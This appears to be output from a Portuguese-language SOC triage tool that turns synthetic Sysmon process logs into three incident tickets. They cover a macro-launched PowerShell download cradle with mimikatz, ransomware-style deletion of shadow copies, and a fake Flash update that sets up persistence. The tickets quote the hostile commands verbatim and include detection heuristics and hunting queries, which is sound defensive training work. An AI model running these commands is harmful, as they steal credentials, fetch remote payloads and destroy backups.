@@ -1,0 +1,237 @@
+14 eventos de criação de processo reconhecidos (CSV) em 15 linhas
+
+======================================================================
+TICKET DE TRIAGEM — N1 · PROCESSOS                               #001
+Título:  [CRÍTICA] Ferramenta de roubo de credenciais (mimikatz) + winword.exe iniciou powershell.exe · host HOST-B
+Data/hora do início: 21/11/2026 10:14:00 BRT     Analista: ____________
+Regra/origem: classificador heurístico de processos (Sysmon 1/4688) · pontuação 31 (maior evento: 13)
+Ativo: HOST-B · criticidade: (preencher)   Usuário(s): EMPRESA\USER02
+
+O QUE ACONTECEU
+Entre 21/11/2026 10:14:00 e 21/11/2026 10:22:00 BRT, 6 processo(s) suspeito(s) rodaram em HOST-B com EMPRESA\USER02. O primeiro foi winword.exe, iniciado por explorer.exe (documento com macro aberto de downloads/anexo).
+
+LINHA DO TEMPO (BRT) — só processos com pontos
+- 21/11/2026 10:14:00  +2  explorer.exe → winword.exe: WINWORD.EXE /n C:\Users\USER02\Downloads\fatura_novembro.docm
+- 21/11/2026 10:14:07  +13 winword.exe → powershell.exe: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB
+- 21/11/2026 10:15:10  +1  cmd.exe → whoami.exe: whoami /all
+- 21/11/2026 10:15:20  +1  cmd.exe → net.exe: net group "domain admins" /domain
+- 21/11/2026 10:15:31  +1  cmd.exe → nltest.exe: nltest /dclist:
+- 21/11/2026 10:22:00  +10 cmd.exe → m.exe: m.exe "privilege::debug" "sekurlsa::logonpasswords" exit
+
+ÁRVORE DE PROCESSOS (pai → filho)
+  explorer.exe  (PID 1200, fora do log)
+  └─ winword.exe  [10:14:00]  ⚠️ +2
+     └─ powershell.exe  [10:14:07]  ⚠️ +13
+  cmd.exe  (PID 4250, fora do log)
+  └─ whoami.exe  [10:15:10]  ⚠️ +1
+  └─ net.exe  [10:15:20]  ⚠️ +1
+  └─ nltest.exe  [10:15:31]  ⚠️ +1
+  └─ m.exe  [10:22:00]  ⚠️ +10
+
+POWERSHELL DECODIFICADO (o que o -enc escondia)
+- 21/11/2026 10:14:07: IEX (New-Object Net.WebClient).DownloadString("http://203.0.113.50/a.ps1")
+
+EVIDÊNCIAS (fato → por que preocupa → hipótese benigna)
+• [+7] Ferramenta de roubo de credenciais (mimikatz)  —  T1003.001
+    O log mostra: CommandLine = m.exe "privilege::debug" "sekurlsa::logonpasswords" exit
+    Isso sugere:  sekurlsa::logonpasswords lê senhas/hashes da memória do LSASS. Indica atacante com privilégio na máquina.
+    Hipótese benigna: Só em teste de intrusão AUTORIZADO (confirme com o time por canal oficial).
+• [+5] winword.exe iniciou powershell.exe  —  T1204.002, T1059
+    O log mostra: ParentImage = C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE  →  Image = C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    Isso sugere:  Documento do Office/PDF não deveria abrir linha de comando; é o padrão de macro maliciosa.
+    Hipótese benigna: Raro: alguns suplementos (add-ins) corporativos fazem isso. Pergunte à TI se o add-in é conhecido.
+• [+3] PowerShell com comando codificado (-enc)  —  T1027, T1059.001
+    O log mostra: Comando decodificado: IEX (New-Object Net.WebClient).DownloadString("http://203.0.113.50/a.ps1")
+    Isso sugere:  Codificar em Base64 esconde o comando de quem lê o log e de filtros simples.
+    Hipótese benigna: Algumas ferramentas de gestão usam -enc; o conteúdo decodificado é que decide.
+• [+3] PowerShell baixando/executando conteúdo da internet  —  T1105, T1059.001
+    O log mostra: Comando contém IEX / DownloadString / WebClient / Invoke-WebRequest
+    Isso sugere:  Baixar e executar direto na memória é como muitos ataques trazem a segunda etapa (payload).
+    Hipótese benigna: Scripts de instalação legítimos às vezes baixam pacotes; confira o domínio/IP de destino.
+• [+3] Executável rodando de pasta de usuário/temporária (users\public)  —  T1036.005
+    O log mostra: Image = C:\Users\Public\m.exe
+    Isso sugere:  Software corporativo é instalado pela TI em Program Files; malware costuma rodar de Downloads, Temp, Public ou AppData.
+    Hipótese benigna: Instaladores baixados pelo usuário (Zoom, Teams, drivers) também rodam daí. Confira assinatura digital e origem do download.
+• [+3] Rajada de reconhecimento: 3 comandos diferentes em até 10 min  —  T1087, T1016, T1082
+    O log mostra: net user/group, nltest, whoami entre 21/11/2026 10:15:10 e 21/11/2026 10:15:31
+    Isso sugere:  Vários comandos de descoberta em sequência rápida é típico de atacante (ou script dele) mapeando o ambiente.
+    Hipótese benigna: Técnico de suporte investigando um problema; confira quem iniciou (processo pai) e se havia chamado.
+• [+2] Documento com macro aberto de Downloads/anexo  —  T1566.001
+    O log mostra: Linha de comando abre arquivo .docm/.xlsm/.pptm
+    Isso sugere:  Documentos com macro vindos de e-mail/download são a principal porta de entrada de malware via Office.
+    Hipótese benigna: Planilhas internas com macro existem; confira o remetente e se o arquivo é esperado.
+• [+2] Janela oculta (PowerShell -WindowStyle Hidden)  —  T1564.003
+    O log mostra: Linha de comando contém -w hidden
+    Isso sugere:  Esconder a janela evita que o usuário perceba a execução.
+    Hipótese benigna: Scripts de gestão da TI às vezes usam; confira se vem de ferramenta corporativa (SCCM/Intune).
+• [+1] Comando de reconhecimento (whoami, net, ipconfig...)  (x3)  —  T1087, T1016, T1082
+    O log mostra: CommandLine = whoami /all
+    Isso sugere:  Atacante recém-chegado descobre quem é, onde está e quais contas existem.
+    Hipótese benigna: Muito comum em suporte técnico. Sozinho não é alerta; importa quem iniciou e se veio em rajada.
+
+ENRIQUECIMENTO / IOCs (defangados)
+| IOC | Tipo | Fonte consultada | Resultado |
+|---|---|---|---|
+| aa11bb22cc33dd44ee55ff6677889900aabbccddeeff00112233445566778899 | SHA256 (m.exe) | VirusTotal | (preencher) |
+| hxxp://203[.]0[.]113[.]50/a.ps1 | URL na linha de comando | VirusTotal / URLhaus / proxy | (preencher) |
+| EMPRESA\USER02 | conta que executou | AD / dono da conta | (preencher) |
+
+ESCOPO VERIFICADO
+- Outros hosts com o mesmo hash/URL: (preencher após busca no SIEM/EDR)
+- Houve execução de código suspeito? SIM · roubo de credencial? SIM (ver R08)
+
+CLASSIFICAÇÃO
+- [x] TP  [ ] FP  [ ] Benigno-TP  [ ] Inconclusivo   (TP provável — confirmar com enriquecimento)
+- Severidade: CRÍTICA — justificativa: ferramenta de roubo de credenciais (mimikatz); winword.exe iniciou powershell.exe
+- ATT&CK: Credential Access → T1003.001 · Discovery → T1016 · Defense Evasion → T1027 · Defense Evasion → T1036.005 · Execution → T1059 · Execution → T1059.001 · Discovery → T1082 · Discovery → T1087 · Command and Control → T1105 · Execution → T1204.002 · Defense Evasion → T1564.003 · Initial Access → T1566.001
+
+DECISÃO
+- [ ] Fechado — motivo:
+- [x] Escalado ao N2 — horário: ____   🚨 CRÍTICA: escale por telefone/canal de incidente, não só pela fila
+  - O que vi: ferramenta de roubo de credenciais (mimikatz) em HOST-B (EMPRESA\USER02), a partir de 21/11/2026 10:14:00 BRT.
+  - O que já verifiquei: eventos de criação de processo do período (teste_processos.csv); linha do tempo e árvore acima.
+  - O que não consegui verificar: reputação dos hashes/URLs, conexões de rede (Sysmon 3), arquivos criados (Sysmon 11), registro (Sysmon 13), assinatura digital, origem do download.
+  - Por que é relevante: execução maliciosa provável no host com roubo de credenciais.
+  - Recomendação (decisão do N2/N3): avaliar isolamento de HOST-B, bloqueio dos hashes/URLs, reset das credenciais expostas, busca do mesmo padrão em outros hosts.
+
+NÃO VERIFICADO / LACUNAS
+- Este log só tem criação de processo: rede, arquivos e registro precisam de outras fontes (Sysmon 3/11/13, EDR, proxy).
+
+### 🔎 Extras para estudo
+KQL: DeviceProcessEvents | where DeviceName == "HOST-B" | project Timestamp, FileName, ProcessCommandLine, InitiatingProcessFileName, SHA256 | order by Timestamp asc
+SPL: index=sysmon EventCode=1 host="HOST-B" | table _time Image CommandLine ParentImage Hashes | sort _time
+KQL (mesmo hash na empresa): DeviceProcessEvents | where SHA256 == "aa11bb22cc33dd44ee55ff6677889900aabbccddeeff00112233445566778899" | summarize count() by DeviceName
+
+======================================================================
+TICKET DE TRIAGEM — N1 · PROCESSOS                               #002
+Título:  [CRÍTICA] Apagando backups/recuperação do Windows · host HOST-C
+Data/hora do início: 21/11/2026 11:05:00 BRT     Analista: ____________
+Regra/origem: classificador heurístico de processos (Sysmon 1/4688) · pontuação 14 (maior evento: 7)
+Ativo: HOST-C · criticidade: (preencher)   Usuário(s): EMPRESA\USER05
+
+O QUE ACONTECEU
+Entre 21/11/2026 11:05:00 e 21/11/2026 11:05:09 BRT, 2 processo(s) suspeito(s) rodaram em HOST-C com EMPRESA\USER05. O primeiro foi vssadmin.exe, iniciado por cmd.exe (apagando backups/recuperação do windows).
+
+LINHA DO TEMPO (BRT) — só processos com pontos
+- 21/11/2026 11:05:00  +7  cmd.exe → vssadmin.exe: vssadmin delete shadows /all /quiet
+- 21/11/2026 11:05:09  +7  cmd.exe → bcdedit.exe: bcdedit /set {default} recoveryenabled No
+
+ÁRVORE DE PROCESSOS (pai → filho)
+  cmd.exe  (PID 4900, fora do log)
+  └─ vssadmin.exe  [11:05:00]  ⚠️ +7
+  └─ bcdedit.exe  [11:05:09]  ⚠️ +7
+
+EVIDÊNCIAS (fato → por que preocupa → hipótese benigna)
+• [+7] Apagando backups/recuperação do Windows  (x2)  —  T1490
+    O log mostra: CommandLine = vssadmin delete shadows /all /quiet
+    Isso sugere:  Apagar cópias de sombra e desligar a recuperação é o passo típico ANTES de criptografar (ransomware).
+    Hipótese benigna: Quase nunca legítimo; no máximo manutenção de servidor planejada e documentada.
+
+ENRIQUECIMENTO / IOCs (defangados)
+| IOC | Tipo | Fonte consultada | Resultado |
+|---|---|---|---|
+| (nenhum) | SHA256 | — | só binários do Windows/Program Files: são ferramentas legítimas usadas de forma maliciosa (LOLBins); o IOC é o COMANDO, não o hash |
+| EMPRESA\USER05 | conta que executou | AD / dono da conta | (preencher) |
+
+ESCOPO VERIFICADO
+- Outros hosts com o mesmo hash/URL: (preencher após busca no SIEM/EDR)
+- Houve execução de código suspeito? SIM · roubo de credencial? não visto neste log
+
+CLASSIFICAÇÃO
+- [x] TP  [ ] FP  [ ] Benigno-TP  [ ] Inconclusivo   (TP provável — confirmar com enriquecimento)
+- Severidade: CRÍTICA — justificativa: apagando backups/recuperação do windows
+- ATT&CK: Impact → T1490
+
+DECISÃO
+- [ ] Fechado — motivo:
+- [x] Escalado ao N2 — horário: ____   🚨 CRÍTICA: escale por telefone/canal de incidente, não só pela fila
+  - O que vi: apagando backups/recuperação do windows em HOST-C (EMPRESA\USER05), a partir de 21/11/2026 11:05:00 BRT.
+  - O que já verifiquei: eventos de criação de processo do período (teste_processos.csv); linha do tempo e árvore acima.
+  - O que não consegui verificar: reputação dos hashes/URLs, conexões de rede (Sysmon 3), arquivos criados (Sysmon 11), registro (Sysmon 13), assinatura digital, origem do download.
+  - Por que é relevante: execução maliciosa provável no host e preparação de ransomware.
+  - Recomendação (decisão do N2/N3): avaliar isolamento de HOST-C, bloqueio dos hashes/URLs, busca do mesmo padrão em outros hosts.
+
+NÃO VERIFICADO / LACUNAS
+- Este log só tem criação de processo: rede, arquivos e registro precisam de outras fontes (Sysmon 3/11/13, EDR, proxy).
+
+### 🔎 Extras para estudo
+KQL: DeviceProcessEvents | where DeviceName == "HOST-C" | project Timestamp, FileName, ProcessCommandLine, InitiatingProcessFileName, SHA256 | order by Timestamp asc
+SPL: index=sysmon EventCode=1 host="HOST-C" | table _time Image CommandLine ParentImage Hashes | sort _time
+
+======================================================================
+TICKET DE TRIAGEM — N1 · PROCESSOS                               #003
+Título:  [ALTA] Criação de tarefa agendada apontando para pasta de usuário/oculta + Nome de 'atualização' falsa / software descontinuado · host HOST-E
+Data/hora do início: 21/11/2026 12:40:00 BRT     Analista: ____________
+Regra/origem: classificador heurístico de processos (Sysmon 1/4688) · pontuação 9 (maior evento: 5)
+Ativo: HOST-E · criticidade: (preencher)   Usuário(s): EMPRESA\USER09
+
+O QUE ACONTECEU
+Entre 21/11/2026 12:40:00 e 21/11/2026 12:40:30 BRT, 2 processo(s) suspeito(s) rodaram em HOST-E com EMPRESA\USER09. O primeiro foi flashplayer_update.exe, iniciado por chrome.exe (executável rodando de pasta de usuário/temporária (downloads)).
+
+LINHA DO TEMPO (BRT) — só processos com pontos
+- 21/11/2026 12:40:00  +5  chrome.exe → flashplayer_update.exe: "C:\Users\USER09\Downloads\FlashPlayer_update.exe"
+- 21/11/2026 12:40:30  +4  flashplayer_update.exe → schtasks.exe: schtasks /create /tn "AdobeUpdater" /tr C:\Users\Public\upd.exe /sc onlogon
+
+ÁRVORE DE PROCESSOS (pai → filho)
+  chrome.exe  (PID 6900, fora do log)
+  └─ flashplayer_update.exe  [12:40:00]  ⚠️ +5
+     └─ schtasks.exe  [12:40:30]  ⚠️ +4
+
+EVIDÊNCIAS (fato → por que preocupa → hipótese benigna)
+• [+4] Criação de tarefa agendada apontando para pasta de usuário/oculta  —  T1053.005
+    O log mostra: CommandLine = schtasks /create /tn "AdobeUpdater" /tr C:\Users\Public\upd.exe /sc onlogon
+    Isso sugere:  Tarefa agendada faz o programa voltar a rodar sozinho (persistência).
+    Hipótese benigna: A TI cria tarefas legítimas (backup, inventário). Confira o nome, o programa (/tr) e quem criou.
+• [+3] Nome de 'atualização' falsa / software descontinuado  —  T1036, T1189
+    O log mostra: Nome/caminho: C:\Users\USER09\Downloads\FlashPlayer_update.exe
+    Isso sugere:  Adobe Flash foi descontinuado em 2020 e navegadores se atualizam sozinhos; 'update' baixado pelo usuário é isca clássica (FakeUpdates/SocGholish).
+    Hipótese benigna: Praticamente nenhuma para Flash. Para outros nomes, confirme com a TI se havia atualização planejada.
+• [+2] Executável rodando de pasta de usuário/temporária (downloads)  —  T1204.002
+    O log mostra: Image = C:\Users\USER09\Downloads\FlashPlayer_update.exe
+    Isso sugere:  Software corporativo é instalado pela TI em Program Files; malware costuma rodar de Downloads, Temp, Public ou AppData.
+    Hipótese benigna: Instaladores baixados pelo usuário (Zoom, Teams, drivers) também rodam daí. Confira assinatura digital e origem do download.
+
+ENRIQUECIMENTO / IOCs (defangados)
+| IOC | Tipo | Fonte consultada | Resultado |
+|---|---|---|---|
+| 0f1e2d3c4b5a69788796a5b4c3d2e1f00f1e2d3c4b5a69788796a5b4c3d2e1f0 | SHA256 (flashplayer_update.exe) | VirusTotal | (preencher) |
+| C:\Users\USER09\Downloads\FlashPlayer_update.exe | arquivo criado/usado | EDR / busca no host | (preencher) |
+| C:\Users\Public\upd.exe | arquivo criado/usado | EDR / busca no host | (preencher) |
+| EMPRESA\USER09 | conta que executou | AD / dono da conta | (preencher) |
+
+ESCOPO VERIFICADO
+- Outros hosts com o mesmo hash/URL: (preencher após busca no SIEM/EDR)
+- Houve execução de código suspeito? SIM · roubo de credencial? não visto neste log
+
+CLASSIFICAÇÃO
+- [x] TP  [ ] FP  [ ] Benigno-TP  [ ] Inconclusivo   (TP provável — confirmar com enriquecimento)
+- Severidade: ALTA — justificativa: criação de tarefa agendada apontando para pasta de usuário/oculta; nome de 'atualização' falsa / software descontinuado
+- ATT&CK: Defense Evasion → T1036 · Persistence → T1053.005 · Initial Access → T1189 · Execution → T1204.002
+
+DECISÃO
+- [ ] Fechado — motivo:
+- [x] Escalado ao N2 — horário: ____
+  - O que vi: criação de tarefa agendada apontando para pasta de usuário/oculta em HOST-E (EMPRESA\USER09), a partir de 21/11/2026 12:40:00 BRT.
+  - O que já verifiquei: eventos de criação de processo do período (teste_processos.csv); linha do tempo e árvore acima.
+  - O que não consegui verificar: reputação dos hashes/URLs, conexões de rede (Sysmon 3), arquivos criados (Sysmon 11), registro (Sysmon 13), assinatura digital, origem do download.
+  - Por que é relevante: execução maliciosa provável no host.
+  - Recomendação (decisão do N2/N3): avaliar isolamento de HOST-E, bloqueio dos hashes/URLs, busca do mesmo padrão em outros hosts.
+
+NÃO VERIFICADO / LACUNAS
+- Este log só tem criação de processo: rede, arquivos e registro precisam de outras fontes (Sysmon 3/11/13, EDR, proxy).
+
+### 🔎 Extras para estudo
+KQL: DeviceProcessEvents | where DeviceName == "HOST-E" | project Timestamp, FileName, ProcessCommandLine, InitiatingProcessFileName, SHA256 | order by Timestamp asc
+SPL: index=sysmon EventCode=1 host="HOST-E" | table _time Image CommandLine ParentImage Hashes | sort _time
+KQL (mesmo hash na empresa): DeviceProcessEvents | where SHA256 == "0f1e2d3c4b5a69788796a5b4c3d2e1f00f1e2d3c4b5a69788796a5b4c3d2e1f0" | summarize count() by DeviceName
+
+===== RESUMO POR HOST =====
+  Host Severidade  Pontuacao  Suspeitos       Usuarios                                       Regras
+HOST-B    CRÍTICA         31          6 EMPRESA\USER02 R01, R04, R05, R06, R07, R08, R13, R13+, R15
+HOST-C    CRÍTICA         14          2 EMPRESA\USER05                                          R09
+HOST-E       ALTA          9          2 EMPRESA\USER09                                R01, R02, R11
+HOST-A      BAIXA          1          1 EMPRESA\USER01                                          R13
+HOST-D          -          0          0 EMPRESA\USER07                                             
+
+3 ticket(s) gerado(s); 2 host(s) sem ticket (BAIXA ou sem sinais).
+ℹ️ BAIXA (sem ticket, mas dê uma olhada): HOST-A: Comando de reconhecimento (whoami, net, ipconfig...)
